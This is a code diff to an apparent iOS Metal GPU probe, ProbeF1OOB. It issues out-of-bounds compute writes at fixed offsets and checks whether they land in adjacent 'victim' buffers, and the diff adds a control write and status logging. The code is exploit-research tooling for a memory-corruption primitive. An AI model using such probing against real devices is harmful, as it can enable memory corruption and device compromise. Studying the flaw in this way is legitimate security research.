@@ -186,6 +186,27 @@ void ProbeF1OOB(void) {
     }
 
     id<MTLCommandQueue> q = [dev newCommandQueue];
+    uint32_t selfLim = alloc / 4;  // max uint32 index that stays inside the mapping
+
+    // Control: an in-bounds GPU write must show up in the CPU mapping.
+    {
+        uint32_t idx = 4;
+        uint32_t val = 0xAABBCCDD;
+        id<MTLCommandBuffer> cb = [q commandBuffer];
+        id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+        [enc setComputePipelineState:pso];
+        [enc setBuffer:f1 offset:0 atIndex:0];
+        [enc setBytes:&idx length:sizeof(idx) atIndex:1];
+        [enc setBytes:&val length:sizeof(val) atIndex:2];
+        [enc dispatchThreads:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+        [enc endEncoding];
+        [cb commit];
+        [cb waitUntilCompleted];
+        uint32_t seen = (base && idx < selfLim) ? ((uint32_t *)base)[idx] : 0;
+        [[ProbeLog shared] log:@"F1OOB control idx=0x%x status=%ld cpu=0x%x expected=0x%x",
+            idx * 4, (long)cb.status, seen, val];
+    }
+
     const uint32_t deltas[] = { 0x10000, 0x14000, 0x18000, 0x1c000, 0x20000 };
     for (size_t di = 0; di < sizeof(deltas) / sizeof(deltas[0]); di++) {
         uint32_t idx = deltas[di] / 4;
@@ -198,8 +219,11 @@ void ProbeF1OOB(void) {
         [enc setBytes:&val length:sizeof(val) atIndex:2];
         [enc dispatchThreads:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
         [enc endEncoding];
+        [[ProbeLog shared] log:@"F1OOB dispatch idx=0x%x val=0x%x", idx * 4, val];
         [cb commit];
         [cb waitUntilCompleted];
+        [[ProbeLog shared] log:@"F1OOB wait idx=0x%x status=%ld error=%@",
+            idx * 4, (long)cb.status, cb.error];
         int hits = 0;
         for (int i = 0; i < NV; i++) {
             uint32_t *p = (uint32_t *)victims[i].contents;
@@ -209,7 +233,7 @@ void ProbeF1OOB(void) {
         }
         [[ProbeLog shared] log:@"F1OOB: idx=0x%x val=0x%x status=%ld victim_hits=%d self=0x%x",
             idx * 4, val, (long)cb.status, hits,
-            (base && idx < 0x40000) ? ((uint32_t *)base)[idx] : 0];
+            (base && idx < selfLim) ? ((uint32_t *)base)[idx] : 0xFFFFFFFFu];
     }
 
     if (@available(iOS 16.0, *)) {
@@ -229,8 +253,11 @@ void ProbeF1OOB(void) {
             [enc setBytes:&val length:sizeof(val) atIndex:2];
             [enc dispatchThreads:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
             [enc endEncoding];
+            [[ProbeLog shared] log:@"F1OOB target dispatch victim=%d idx=0x%x", i, idx * 4];
             [cb commit];
             [cb waitUntilCompleted];
+            [[ProbeLog shared] log:@"F1OOB target wait victim=%d status=%ld error=%@",
+                i, (long)cb.status, cb.error];
             uint32_t *p = (uint32_t *)victims[i].contents;
             int hits = 0;
             for (int j = 0; j < 0x4000 / 4; j++) {
@@ -238,7 +265,7 @@ void ProbeF1OOB(void) {
             }
             [[ProbeLog shared] log:@"F1OOB target: victim=%d delta=0x%llx idx=0x%x status=%ld hits=%d self=0x%x",
                 i, (unsigned long long)delta, idx * 4, (long)cb.status, hits,
-                (base && idx < 0x40000) ? ((uint32_t *)base)[idx] : 0];
+                (base && idx < selfLim) ? ((uint32_t *)base)[idx] : 0xFFFFFFFFu];
         }
     }
 
